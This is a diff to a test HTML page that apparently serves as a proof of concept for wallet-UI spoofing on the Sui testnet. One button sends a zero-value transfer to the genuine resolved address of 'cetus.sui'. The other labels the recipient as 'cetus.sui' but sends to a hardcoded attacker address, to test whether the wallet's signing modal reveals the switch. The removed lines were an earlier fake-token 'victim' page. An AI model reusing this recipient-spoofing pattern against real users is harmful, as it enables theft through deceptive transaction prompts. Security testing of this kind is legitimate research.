@@ -3,19 +3,67 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>App A - Victim</title>
+<title>SuiNS Test</title>
 </head>
 <body>
-<p>App A - Victim DApp</p>
-<button id="btn">Save Fake Token</button>
-<p id="status">Ready</p>
-<p id="origin"></p>
-<script>
-document.getElementById("origin").textContent = "Origin: " + location.origin + " | Host: " + location.host;
-document.getElementById("btn").onclick = () => {
-  localStorage.setItem("cetus_auth_token", "SECRET_TOKEN_A_12345");
-  document.cookie = "session=SECRET_COOKIE_A_12345; path=/";
-  document.getElementById("status").textContent = "Saved: cetus_auth_token = SECRET_TOKEN_A_12345";
+<p>SuiNS Test - Testnet Only, Preview Only</p>
+<p>Trusted name: cetus.sui</p>
+<button id="btn1">1 - Send to Real cetus.sui (resolved)</button>
+<br><br>
+<button id="btn2">2 - Send to cetus.sui (claimed, actually attacker addr)</button>
+<p id="status">Ready - check modal, then Reject</p>
+<script type="module">
+import { getWallets } from "https://esm.sh/@mysten/wallet-standard@0.16.0";
+import { Transaction } from "https://esm.sh/@mysten/sui@1.36.0/transactions";
+import { SuiClient, getFullnodeUrl } from "https://esm.sh/@mysten/sui@1.36.0/client";
+
+const ATTACKER = "[STRIPPED 66 bytes]";
+const status = document.getElementById("status");
+function log(m) { status.textContent = m; }
+
+async function getWallet() {
+  const wallets = getWallets().get();
+  const wallet = wallets.find(w => w.name.toLowerCase().includes("slush")) || wallets[0];
+  if (!wallet) { log("No wallet. Open inside Slush App Browser."); return null; }
+  await wallet.features["standard:connect"].connect();
+  return wallet;
+}
+
+document.getElementById("btn1").onclick = async () => {
+  try {
+    const wallet = await getWallet();
+    if (!wallet) return;
+    const account = wallet.accounts[0];
+    log("Resolving cetus.sui...");
+    const client = new SuiClient({ url: getFullnodeUrl("testnet") });
+    const resolved = await client.resolveNameServiceAddress({ name: "cetus.sui" });
+    log("cetus.sui resolves to: " + resolved + " - check modal...");
+    const tx = new Transaction();
+    tx.transferObjects([tx.splitCoins(tx.gas, [0])], resolved);
+    await wallet.features["sui:signTransaction"].signTransaction({
+      transaction: tx,
+      account: account,
+      chain: "sui:testnet"
+    });
+    log("Signed btn1");
+  } catch (e) { log("Btn1 Error / Rejected: " + (e && e.message ? e.message : e)); }
+};
+
+document.getElementById("btn2").onclick = async () => {
+  try {
+    const wallet = await getWallet();
+    if (!wallet) return;
+    const account = wallet.accounts[0];
+    log("UI says cetus.sui, but tx goes to: " + ATTACKER + " - check modal...");
+    const tx = new Transaction();
+    tx.transferObjects([tx.splitCoins(tx.gas, [0])], ATTACKER);
+    await wallet.features["sui:signTransaction"].signTransaction({
+      transaction: tx,
+      account: account,
+      chain: "sui:testnet"
+    });
+    log("Signed btn2");
+  } catch (e) { log("Btn2 Error / Rejected: " + (e && e.message ? e.message : e)); }
 };
 </script>
 </body>
